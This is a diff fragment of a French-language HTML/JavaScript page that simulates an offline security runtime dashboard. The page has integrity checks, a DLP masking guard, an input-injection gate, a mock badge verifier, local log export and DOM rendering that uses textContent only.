+        if (digest !== runtimeState.baselineDigest || !policyFrozen) {
+          runtimeState.lifecycle = 'QUARANTINE';
+          runtimeState.currentPhase = 'IDLE';
+          stopTicker();
+          touchModule('INTEGRITY_CHECK', 'ALERT', 'Divergence SHA-256 détectée');
+          touchModule('CORE_ENGINE', 'HALTED', 'Suspension quarantaine');
+          recordAudit('INTEGRITY_CHECK', 'IDLE', 'ERROR', 'ALERTE INTÉGRITÉ : modification non autorisée détectée. Passage en QUARANTINE.');
+          render();
+          return false;
+        }
+        touchModule('INTEGRITY_CHECK', runtimeState.lifecycle === 'RUNNING' ? 'ACTIVE' : 'IDLE', 'Empreinte conforme');
+        recordAudit('INTEGRITY_CHECK', 'IDLE', 'PASS', 'Intégrité vérifiée (' + digest.slice(0, 12) + '…)');
+        return true;
+      }
+
+      /* -----------------------------------------------------------------------
+         REASONING_LOOP : traitement logique déterministe (sans code arbitraire)
+         ----------------------------------------------------------------------- */
+      function evaluateRules(text) {
+        const low = text.toLowerCase();
+        if (low.indexOf('capteur') !== -1 || low.indexOf('temp') !== -1) {
+          return { intent: 'LECTURE_TELEMETRIE_LOCALE', directive: 'ARCHIVER_MEMOIRE' };
+        }
+        if (low.indexOf('policy') !== -1 || low.indexOf('offline') !== -1) {
+          return { intent: 'CONTROLE_ISOLATION', directive: 'CONFIRMER_RESEAU_BLOQUE' };
+        }
+        if (low.indexOf('sync') !== -1 || low.indexOf('export') !== -1 || low.indexOf('http') !== -1) {
+          return { intent: 'TENTATIVE_TRANSFERT', directive: 'FILTRER_DLP_STRICT' };
+        }
+        return { intent: 'TRAITEMENT_LOCAL_SUR', directive: 'JOURNALISER_EXECUTION' };
+      }
+
+      /* -----------------------------------------------------------------------
+         DLP_GUARD : inspection et assainissement des flux de données
+         ----------------------------------------------------------------------- */
+      function logDlp(cycle, ruleId, verdict, severity, preview) {
+        runtimeState.dlpJournal.unshift({
+          seq: runtimeState.dlpJournal.length + 1,
+          timestamp: new Date().toISOString(),
+          cycle: cycle,
+          ruleId: ruleId,
+          verdict: verdict,
+          severity: severity,
+          preview: preview.slice(0, 140)
+        });
+        if (runtimeState.dlpJournal.length > 150) runtimeState.dlpJournal.length = 150;
+      }
+
+      function runDlpGuard(cycle, text) {
+        let verdict = 'ALLOW';
+        let highestSeverity = 'LOW';
+        const matched = [];
+        let masked = text;
+        for (let i = 0; i < DLP_RULES.length; i++) {
+          const rule = DLP_RULES[i];
+          const flags = rule.pattern.flags.indexOf('g') === -1 ? rule.pattern.flags + 'g' : rule.pattern.flags;
+          const rx = new RegExp(rule.pattern.source, flags);
+          if (rx.test(masked)) {
+            matched.push(rule.id);
+            masked = masked.replace(rx, '[MASQUÉ:' + rule.id + ']');
+            if (rule.action === 'BLOCKED') {
+              verdict = 'BLOCKED';
+              highestSeverity = 'CRITICAL';
+            } else if (verdict !== 'BLOCKED') {
+              verdict = 'REDACTED';
+              if (highestSeverity === 'LOW') highestSeverity = rule.severity;
+            }
+          }
+        }
+        logDlp(cycle, matched.length ? matched[0] : 'DLP-CLEAN', verdict, highestSeverity, masked);
+        return { verdict: verdict, matched: matched, preview: masked };
+      }
+
+      /* -----------------------------------------------------------------------
+         BOUCLE D'EXÉCUTION : PERCEPTION → MEMORY → REASONING → ACTION → FEEDBACK
+         ----------------------------------------------------------------------- */
+      function executeCycle(rawInput, sourceLabel) {
+        try {
+          if (runtimeState.lifecycle === 'QUARANTINE') {
+            recordAudit('CORE_ENGINE', 'IDLE', 'BLOCK', 'Exécution refusée : quarantaine active');
+            render();
+            return;
+          }
+          if (runtimeState.lifecycle === 'STOPPED') {
+            startRuntime();
+          }
+
+          runtimeState.cycleCount += 1;
+          const cycle = runtimeState.cycleCount;
+          const now = new Date().toISOString();
+          runtimeState.lastTickAt = now;
+
+          // 1. PERCEPTION (INPUT_GATE)
+          runtimeState.currentPhase = 'PERCEPTION';
+          const cleanInput = typeof rawInput === 'string' ? rawInput.trim() : '';
+          if (!cleanInput) {
+            touchModule('INPUT_GATE', 'ALERT', 'Entrée vide rejetée');
+            recordAudit('INPUT_GATE', 'PERCEPTION', 'WARN', '[' + sourceLabel + '] Entrée vide refusée');
+            runtimeState.currentPhase = 'FEEDBACK';
+            render();
+            return;
+          }
+          if (cleanInput.length > SEALED_POLICY.maxInputLength) {
+            touchModule('INPUT_GATE', 'ALERT', 'Taille excessive rejetée');
+            recordAudit('INPUT_GATE', 'PERCEPTION', 'BLOCK', '[' + sourceLabel + '] Longueur supérieure à ' + SEALED_POLICY.maxInputLength);
+            runtimeState.currentPhase = 'FEEDBACK';
+            render();
+            return;
+          }
+          for (let i = 0; i < INJECTION_RULES.length; i++) {
+            const rule = INJECTION_RULES[i];
+            if (rule.pattern.test(cleanInput)) {
+              touchModule('INPUT_GATE', 'ALERT', 'Injection refusée (' + rule.id + ')');
+              recordAudit('INPUT_GATE', 'PERCEPTION', 'BLOCK', '[' + sourceLabel + '] INJECTION BLOQUÉE : ' + rule.label);
+              logDlp(cycle, rule.id, 'BLOCKED', 'CRITICAL', cleanInput);
+              runtimeState.currentPhase = 'FEEDBACK';
+              touchModule('CORE_ENGINE', 'ACTIVE', 'Cycle #' + cycle + ' intercepté');
+              recordAudit('CORE_ENGINE', 'FEEDBACK', 'WARN', 'Cycle #' + cycle + ' interrompu par INPUT_GATE');
+              render();
+              return;
+            }
+          }
+          const sanitized = cleanInput.replace(/[\u0000-\u001F\u007F]/g, ' ');
+          touchModule('INPUT_GATE', 'ACTIVE', 'Signal validé (' + sanitized.length + ' car.)');
+          recordAudit('INPUT_GATE', 'PERCEPTION', 'PASS', '[' + sourceLabel + '] Entrée validée');
+
+          // 2. MEMORY (MEMORY_TRACE)
+          runtimeState.currentPhase = 'MEMORY';
+          const frameHash = sha256Hex(cycle + '|' + now + '|' + sanitized);
+          touchModule('MEMORY_TRACE', 'ACTIVE', 'Trame #' + cycle + ' mémorisée');
+          recordAudit('MEMORY_TRACE', 'MEMORY', 'INFO', 'Trame #' + cycle + ' enregistrée (' + frameHash.slice(0, 10) + '…)');
+
+          // 3. REASONING (REASONING_LOOP)
+          runtimeState.currentPhase = 'REASONING';
+          const decision = evaluateRules(sanitized);
+          touchModule('REASONING_LOOP', 'ACTIVE', decision.intent);
+          recordAudit('REASONING_LOOP', 'REASONING', 'INFO', decision.intent + ' → ' + decision.directive);
+
+          // 4. ACTION (DLP_GUARD)
+          runtimeState.currentPhase = 'ACTION';
+          const dlp = runDlpGuard(cycle, sanitized);
+          if (dlp.verdict === 'BLOCKED') {
+            touchModule('DLP_GUARD', 'ALERT', 'Flux bloqué (' + dlp.matched.join(', ') + ')');
+            recordAudit('DLP_GUARD', 'ACTION', 'BLOCK', 'Flux bloqué par Z-PUCE-V9-DLP-CLOCH : ' + dlp.matched.join(', '));
+          } else if (dlp.verdict === 'REDACTED') {
+            touchModule('DLP_GUARD', 'ACTIVE', 'Données masquées (' + dlp.matched.length + ')');
+            recordAudit('DLP_GUARD', 'ACTION', 'WARN', 'Flux assaini localement : ' + dlp.matched.join(', '));
+          } else {
+            touchModule('DLP_GUARD', 'ACTIVE', 'Flux conforme (ALLOW)');
+            recordAudit('DLP_GUARD', 'ACTION', 'PASS', 'Action locale exécutée : ' + decision.directive);
+          }
+
+          runtimeState.memoryTrace.unshift({
+            cycle: cycle,
+            timestamp: now,
+            summary: dlp.preview.slice(0, 80),
+            intent: decision.intent,
+            hash: frameHash
+          });
+          if (runtimeState.memoryTrace.length > SEALED_POLICY.maxMemoryFrames) {
+            runtimeState.memoryTrace.length = SEALED_POLICY.maxMemoryFrames;
+          }
+
+          // 5. FEEDBACK (CORE_ENGINE)
+          runtimeState.currentPhase = 'FEEDBACK';
+          touchModule('CORE_ENGINE', 'ACTIVE', 'Cycle #' + cycle + ' terminé');
+          recordAudit('CORE_ENGINE', 'FEEDBACK', 'PASS', 'Boucle PERCEPTION→MEMORY→REASONING→ACTION→FEEDBACK terminée (Cycle #' + cycle + ')');
+          render();
+        } catch (err) {
+          const msg = err && err.message ? err.message : 'Erreur interne';
+          touchModule('CORE_ENGINE', 'ALERT', 'Erreur interceptée');
+          recordAudit('CORE_ENGINE', 'FEEDBACK', 'ERROR', 'Exception capturée : ' + msg);
+          render();
+        }
+      }
+
+      /* -----------------------------------------------------------------------
+         BADGE_VERIFY : vérification expérimentale locale des identifiants
+         ----------------------------------------------------------------------- */
+      function verifyBadge(rawBadgeId) {
+        const id = String(rawBadgeId || '').trim().toUpperCase();
+        const validSyntax = /^Z9-CERT-\d{4}-[A-Z0-9]{3,12}-\d{2}$/.test(id);
+        const rec = LOCAL_TEST_BADGES[id] || null;
+        const digest = sha256Hex(id + '|' + (rec ? rec.seed : 'UNKNOWN') + '|Z-PUCE-V9-DLP-CLOCH');
+        let notExpired = false;
+        let status = 'INVALIDE';
+
+        if (validSyntax && rec) {
+          notExpired = new Date(rec.expiresAt).getTime() > Date.now();
+          if (rec.revoked) status = 'REVOQUE';
+          else if (!notExpired) status = 'EXPIRE';
+          else status = 'SIMULATION_VALIDE';
+        }
+
+        runtimeState.lastBadge = {
+          badgeId: id || '(VIDE)',
+          checkedAt: new Date().toISOString(),
+          validSyntax: validSyntax,
+          notExpired: notExpired,
+          status: status,
+          namespace: rec ? rec.namespace : 'HORS_REGISTRE_LOCAL',
+          role: rec ? rec.role : 'AUCUN',
+          expiresAt: rec ? rec.expiresAt : 'N/A',
+          digest: digest,
+          disclaimer: SIMULATION_DISCLAIMER
+        };
+
+        touchModule('BADGE_VERIFY', status === 'SIMULATION_VALIDE' ? 'ACTIVE' : 'ALERT', id + ' → ' + status);
+        recordAudit('BADGE_VERIFY', runtimeState.currentPhase, status === 'SIMULATION_VALIDE' ? 'PASS' : 'WARN', 'Badge simulé ' + id + ' : ' + status);
+        render();
+      }
+
+      function stopTicker() {
+        if (runtimeState.loopTimer !== null) {
+          clearInterval(runtimeState.loopTimer);
+          runtimeState.loopTimer = null;
+        }
+      }
+
+      function startRuntime() {
+        if (runtimeState.lifecycle === 'QUARANTINE') {
+          recordAudit('CORE_ENGINE', 'IDLE', 'BLOCK', 'Démarrage refusé : restaurer le scellement intégrité');
+          render();
+          return;
+        }
+        if (runtimeState.lifecycle === 'RUNNING') return;
+        runtimeState.lifecycle = 'RUNNING';
+        runtimeState.startedAt = new Date().toISOString();
+        Object.keys(runtimeState.modules).forEach(function (k) {
+          runtimeState.modules[k].health = 'ACTIVE';
+        });
+        touchModule('CORE_ENGINE', 'ACTIVE', 'Boucle autonome active');
+        recordAudit('CORE_ENGINE', 'IDLE', 'PASS', 'Démarrage AI23N-RUNTIME + Z-PUCE-V9-DLP-CLOCH (local offline)');
+        verifyIntegrity();
+        stopTicker();
+        runtimeState.loopTimer = setInterval(function () {
+          if (runtimeState.lifecycle === 'RUNNING') {
+            const payload = SAMPLE_SIGNALS[runtimeState.sampleCursor % SAMPLE_SIGNALS.length];
+            runtimeState.sampleCursor += 1;
+            executeCycle(payload, 'CYCLE_AUTO');
+          }
+        }, 3200);
+        render();
+      }
+
+      function stopRuntime() {
+        stopTicker();
+        if (runtimeState.lifecycle === 'STOPPED') return;
+        runtimeState.lifecycle = 'STOPPED';
+        runtimeState.currentPhase = 'IDLE';
+        Object.keys(runtimeState.modules).forEach(function (k) {
+          if (runtimeState.modules[k].health !== 'ALERT') {
+            runtimeState.modules[k].health = 'IDLE';
+          }
+        });
+        touchModule('CORE_ENGINE', 'IDLE', 'Arrêt propre');
+        recordAudit('CORE_ENGINE', 'IDLE', 'INFO', 'Arrêt manuel du runtime après ' + runtimeState.cycleCount + ' cycle(s)');
+        render();
+      }
+
+      function exportLogs() {
+        try {
+          const payload = JSON.stringify({
+            disclaimer: SIMULATION_DISCLAIMER,
+            exportedAt: new Date().toISOString(),
+            runtime: SEALED_POLICY.runtime,
+            modulePackage: SEALED_POLICY.module,
+            mode: 'EXPERIMENTAL / LOCAL / OFFLINE',
+            lifecycle: runtimeState.lifecycle,
+            cycleCount: runtimeState.cycleCount,
+            integrity: {
+              baselineDigest: runtimeState.baselineDigest,
+              currentDigest: runtimeState.currentDigest,
+              tamperSimulated: runtimeState.tamperSimulated
+            },
+            modules: runtimeState.modules,
+            lastBadge: runtimeState.lastBadge,
+            dlpJournal: runtimeState.dlpJournal,
+            memoryTrace: runtimeState.memoryTrace,
+            auditLog: runtimeState.auditLog
+          }, null, 2);
+
+          const blob = new Blob([payload], { type: 'application/json;charset=utf-8' });
+          const url = URL.createObjectURL(blob);
+          const a = document.createElement('a');
+          a.href = url;
+          a.download = 'AI23N-RUNTIME-LOG-' + new Date().toISOString().replace(/[:.]/g, '-') + '.json';
+          document.body.appendChild(a);
+          a.click();
+          document.body.removeChild(a);
+          URL.revokeObjectURL(url);
+          recordAudit('AUDIT_LOG', runtimeState.currentPhase, 'INFO', 'Export local JSON effectué (' + runtimeState.auditLog.length + ' événements)');
+          render();
+        } catch (err) {
+          recordAudit('AUDIT_LOG', runtimeState.currentPhase, 'ERROR', 'Échec export local : ' + (err && err.message ? err.message : 'inconnu'));
+          render();
+        }
+      }
+
+      /* -----------------------------------------------------------------------
+         RENDU DOM SÉCURISÉ (exclusivement textContent, zéro innerHTML)
+         ----------------------------------------------------------------------- */
+      function clearChildren(el) {
+        while (el.firstChild) el.removeChild(el.firstChild);
+      }
+
+      function createCell(text, className) {
+        const td = document.createElement('td');
+        td.textContent = text;
+        if (className) td.className = className;
+        return td;
+      }
+
+      function render() {
+        document.getElementById('top-integrity-hash').textContent = 'SHA-256 : ' + runtimeState.currentDigest.slice(0, 14) + '…';
+        const lcEl = document.getElementById('runtime-lifecycle-label');
+        lcEl.textContent = runtimeState.lifecycle;
+        lcEl.className = 'mono status-text status-' + runtimeState.lifecycle;
+
+        document.getElementById('btn-start').disabled = runtimeState.lifecycle === 'RUNNING';
+        document.getElementById('btn-stop').disabled = runtimeState.lifecycle === 'STOPPED';
+
+        document.getElementById('stat-cycles').textContent = String(runtimeState.cycleCount);
+        document.getElementById('stat-started').textContent = 'Démarrage : ' + (runtimeState.startedAt || '--');
+        document.getElementById('stat-phase').textContent = runtimeState.currentPhase;
+        document.getElementById('stat-last-tick').textContent = 'Dernier battement : ' + (runtimeState.lastTickAt || '--');
+
+        const intEl = document.getElementById('stat-integrity');
+        const intact = runtimeState.currentDigest === runtimeState.baselineDigest;
+        intEl.textContent = intact ? 'CONFORME' : 'ALTÉRÉ';
+        intEl.className = 'stat-value mono ' + (intact ? 'status-PASS' : 'status-ERROR');
+        document.getElementById('stat-digest').textContent = 'Empreinte : ' + runtimeState.currentDigest.slice(0, 16) + '…';
+
+        const dlpBlocked = runtimeState.dlpJournal.filter(function (d) { return d.verdict !== 'ALLOW'; }).length;
+        document.getElementById('stat-dlp-count').textContent = String(dlpBlocked);
+        document.getElementById('stat-audit-count').textContent = 'Audit horodaté : ' + runtimeState.auditLog.length + ' entrée(s)';
+
+        // Mise en évidence de la phase active dans la boucle
+        const steps = document.querySelectorAll('#loop-track .loop-step');
+        for (let i = 0; i < steps.length; i++) {
+          const step = steps[i];
+          if (step.getAttribute('data-phase') === runtimeState.currentPhase) {
+            step.classList.add('active');
+          } else {
+            step.classList.remove('active');
+          }
+        }
+
+        // Modules
+        const modGrid = document.getElementById('modules-grid');
+        clearChildren(modGrid);
+        Object.keys(runtimeState.modules).forEach(function (id) {
+          const mod = runtimeState.modules[id];
+          const card = document.createElement('div');
+          card.className = 'module-card';
+
+          const header = document.createElement('div');
+          header.className = 'module-header';
+          const name = document.createElement('span');
+          name.className = 'module-name mono';
+          name.textContent = id;
+          const st = document.createElement('span');
+          st.className = 'status-text mono status-' + mod.health;
+          st.textContent = mod.health;
+          header.appendChild(name);
+          header.appendChild(st);
+
+          const role = document.createElement('div');
+          role.className = 'module-role';
+          role.textContent = mod.role;
+
+          const meta = document.createElement('div');
+          meta.className = 'module-meta mono';
+          const ops = document.createElement('span');
+          ops.textContent = 'Ops : ' + mod.ops;
+          const note = document.createElement('span');
+          note.textContent = mod.note;
+          meta.appendChild(ops);
+          meta.appendChild(note);
+
+          card.appendChild(header);
+          card.appendChild(role);
+          card.appendChild(meta);
+          modGrid.appendChild(card);
+        });
+
+        // Console d'événements
+        const sevFilter = document.getElementById('severity-filter').value;
+        const auditBody = document.getElementById('audit-tbody');
+        clearChildren(auditBody);
+        const filteredAudit = runtimeState.auditLog.filter(function (e) {
+          return sevFilter === 'ALL' || e.severity === sevFilter;
+        });
+        if (filteredAudit.length === 0) {
+          const tr = document.createElement('tr');
+          const td = document.createElement('td');
+          td.colSpan = 8;
+          td.textContent = 'Aucun événement pour ce filtre.';
+          tr.appendChild(td);
+          auditBody.appendChild(tr);
+        } else {
+          filteredAudit.forEach(function (entry) {
+            const tr = document.createElement('tr');
+            tr.appendChild(createCell('#' + entry.seq));
+            tr.appendChild(createCell(entry.timestamp));
+            tr.appendChild(createCell(String(entry.cycle)));
+            tr.appendChild(createCell(entry.phase));
+            tr.appendChild(createCell(entry.module));
+            tr.appendChild(createCell(entry.severity, 'status-text status-' + entry.severity));
+            tr.appendChild(createCell(entry.message));
+            tr.appendChild(createCell(entry.entryHash.slice(0, 12) + '…'));
+            auditBody.appendChild(tr);
+          });
+        }
+
+        // Journal DLP
+        document.getElementById('dlp-summary').textContent = runtimeState.dlpJournal.length + ' inspection(s)';
+        const dlpBody = document.getElementById('dlp-tbody');
+        clearChildren(dlpBody);
+        if (runtimeState.dlpJournal.length === 0) {
+          const tr = document.createElement('tr');
+          const td = document.createElement('td');
+          td.colSpan = 7;
+          td.textContent = 'Aucune inspection DLP enregistrée. Démarrez le runtime ou soumettez un signal.';
+          tr.appendChild(td);
+          dlpBody.appendChild(tr);
+        } else {
+          runtimeState.dlpJournal.forEach(function (inc) {
+            const tr = document.createElement('tr');
+            tr.appendChild(createCell('#' + inc.seq));
+            tr.appendChild(createCell(inc.timestamp));
+            tr.appendChild(createCell(String(inc.cycle)));
+            tr.appendChild(createCell(inc.ruleId));
+            tr.appendChild(createCell(inc.verdict, 'status-text status-' + inc.verdict));
+            tr.appendChild(createCell(inc.severity));
+            tr.appendChild(createCell(inc.preview));
+            dlpBody.appendChild(tr);
+          });
+        }
+
+        // Résultat Badge
+        const badgeBox = document.getElementById('badge-result');
+        clearChildren(badgeBox);
+        if (!runtimeState.lastBadge) {
+          badgeBox.textContent = 'Aucune vérification effectuée. Cliquez sur « Vérifier » pour tester un identifiant simulé.';
+        } else {
+          const b = runtimeState.lastBadge;
+          const rows = [
+            ['Identifiant', b.badgeId, ''],
+            ['Statut (simulation)', b.status, 'status-text status-' + b.status],
+            ['Syntaxe conforme', b.validSyntax ? 'OUI' : 'NON', ''],
+            ['Espace de noms', b.namespace, ''],
+            ['Rôle déclaré', b.role, ''],
+            ['Expiration', b.expiresAt, ''],
+            ['Empreinte locale SHA-256', b.digest.slice(0, 24) + '…', ''],
+            ['Mention obligatoire', b.disclaimer, '']
+          ];
+          rows.forEach(function (r) {
+            const line = document.createElement('div');
+            line.className = 'kv-line';
+            const k = document.createElement('span');
+            k.className = 'kv-key';
+            k.textContent = r[0];
+            const v = document.createElement('span');
+            v.className = 'kv-val ' + r[2];
+            v.textContent = r[1];
+            line.appendChild(k);
+            line.appendChild(v);
+            badgeBox.appendChild(line);
+          });
+        }
+      }
+
+      /* -----------------------------------------------------------------------
+         INITIALISATION & GESTION DES ÉVÉNEMENTS UTILISATEUR
+         ----------------------------------------------------------------------- */
+      function init() {
+        runtimeState.baselineDigest = computeManifestDigest(false);
+        runtimeState.currentDigest = runtimeState.baselineDigest;
+        recordAudit('INTEGRITY_CHECK', 'IDLE', 'INFO', 'Initialisation autonome BIN.HTML (' + runtimeState.baselineDigest.slice(0, 12) + '…)');
+
+        document.getElementById('btn-start').addEventListener('click', startRuntime);
+        document.getElementById('btn-stop').addEventListener('click', stopRuntime);
+        document.getElementById('btn-export').addEventListener('click', exportLogs);
+        document.getElementById('btn-step').addEventListener('click', function () {
+          const payload = SAMPLE_SIGNALS[runtimeState.sampleCursor % SAMPLE_SIGNALS.length];
+          runtimeState.sampleCursor += 1;
+          executeCycle(payload, 'CYCLE_MANUEL');
+        });
+
+        document.getElementById('input-form').addEventListener('submit', function (ev) {
+          ev.preventDefault();
+          const val = document.getElementById('input-payload').value;
+          executeCycle(val, 'ENTREE_OPERATEUR');
+        });
+
+        document.getElementById('badge-form').addEventListener('submit', function (ev) {
+          ev.preventDefault();
+          verifyBadge(document.getElementById('badge-input').value);
+        });
+
+        document.getElementById('severity-filter').addEventListener('change', render);
+
+        document.getElementById('btn-tamper-test').addEventListener('click', function () {
+          runtimeState.tamperSimulated = true;
+          recordAudit('INTEGRITY_CHECK', 'IDLE', 'WARN', 'Test d’altération déclenché par l’opérateur');
+          verifyIntegrity();
+          render();
+        });
+
+        document.getElementById('btn-restore-seal').addEventListener('click', function () {
+          runtimeState.tamperSimulated = false;
+          runtimeState.lifecycle = 'STOPPED';
+          Object.keys(runtimeState.modules).forEach(function (k) {
+            runtimeState.modules[k].health = 'IDLE';
+          });
+          recordAudit('INTEGRITY_CHECK', 'IDLE', 'PASS', 'Scellement restauré localement');
+          verifyIntegrity();
+          render();
+        });
+
+        const sampleButtons = document.querySelectorAll('[data-sample]');
+        for (let i = 0; i < sampleButtons.length; i++) {
+          sampleButtons[i].addEventListener('click', function () {
+            const payload = this.getAttribute('data-sample') || '';
+            document.getElementById('input-payload').value = payload;
+            executeCycle(payload, 'PRESET_SECURITE');
+          });
+        }
+
+        const badgeButtons = document.querySelectorAll('[data-badge]');
+        for (let i = 0; i < badgeButtons.length; i++) {
+          badgeButtons[i].addEventListener('click', function () {
+            const id = this.getAttribute('data-badge') || '';
+            document.getElementById('badge-input').value = id;
+            verifyBadge(id);
+          });
+        }
+
+        // Gestionnaire global d'erreurs pour garantir la résilience sans fuite
+        window.addEventListener('error', function (ev) {
+          recordAudit('CORE_ENGINE', runtimeState.currentPhase, 'ERROR', 'Erreur runtime capturée : ' + (ev.message || 'inconnue'));
+          render();
+        });
+
+        render();
+      }
+
+      document.addEventListener('DOMContentLoaded', init);
+    })();
+  </script>
+</body>
+</html>
